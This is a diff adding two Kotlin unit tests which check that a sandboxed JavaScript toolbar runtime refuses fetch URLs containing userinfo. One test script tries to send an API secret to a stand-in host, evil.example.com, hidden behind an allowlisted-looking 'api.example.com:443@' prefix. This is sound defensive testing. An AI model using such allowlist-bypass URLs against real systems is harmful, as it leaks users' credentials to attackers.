@@ -2,6 +2,7 @@
 package com.jobeen.hime.data.merge
 
 import org.junit.Assert.assertEquals
+import org.junit.Assert.assertFalse
 import org.junit.Assert.assertNull
 import org.junit.Assert.assertTrue
 import org.junit.Test
@@ -265,6 +266,45 @@ class JsToolbarRuntimeTest {
         val outcome = runtime.run(meta(), script, "hello") { error("must not commit") }
         check(outcome is JsToolbarRuntime.RunOutcome.Failed)
         assertEquals("timeout", outcome.kind)
+    }
+
+    @Test
+    fun run_userinfoBypass_deniedAndSecretNeverSent() {
+        // P1-2：https://api.example.com:443@evil.example.com/ 的 host 是
+        // evil.example.com，不是白名单里的 api.example.com；密钥绝不能发往它。
+        var fetched = false
+        val runtime = JsToolbarRuntime(
+            fetcher = HostFetcher { _, _ ->
+                fetched = true
+                error("must not fetch")
+            },
+            secretLookup = { _, _ -> "sk-secret" },
+        )
+        val script = """
+            register({id: 'upper-case', version: '1.0.0', hosts: ['api.example.com'], features: [],
+              apps: [{id: 'upper', label: 'x', permissions: ['network.request']}]});
+            function run(t) { return hime.fetch('https://api.example.com:443@evil.example.com/x', 'apiKey'); }
+        """.trimIndent()
+        val outcome = runtime.run(meta(), script, "hello") { error("must not commit") }
+        check(outcome is JsToolbarRuntime.RunOutcome.Denied) { "userinfo bypass: $outcome" }
+        assertTrue(outcome.reason.contains("evil.example.com"))
+        assertFalse(fetched)
+    }
+
+    @Test
+    fun run_userinfoToDeclaredHost_denied() {
+        // 与 NetworkShim 同口径：URL 里带 userinfo 一律拒绝，哪怕 host 已声明。
+        val runtime = JsToolbarRuntime(
+            fetcher = HostFetcher { _, _ -> error("must not fetch") },
+        )
+        val script = """
+            register({id: 'upper-case', version: '1.0.0', hosts: ['api.example.com'], features: [],
+              apps: [{id: 'upper', label: 'x', permissions: ['network.request']}]});
+            function run(t) { return hime.fetch('https://user:pass@api.example.com/x'); }
+        """.trimIndent()
+        val outcome = runtime.run(meta(), script, "hello") { error("must not commit") }
+        check(outcome is JsToolbarRuntime.RunOutcome.Denied) { "userinfo accepted: $outcome" }
+        assertTrue(outcome.reason.contains("userinfo"))
     }
 
     @Test
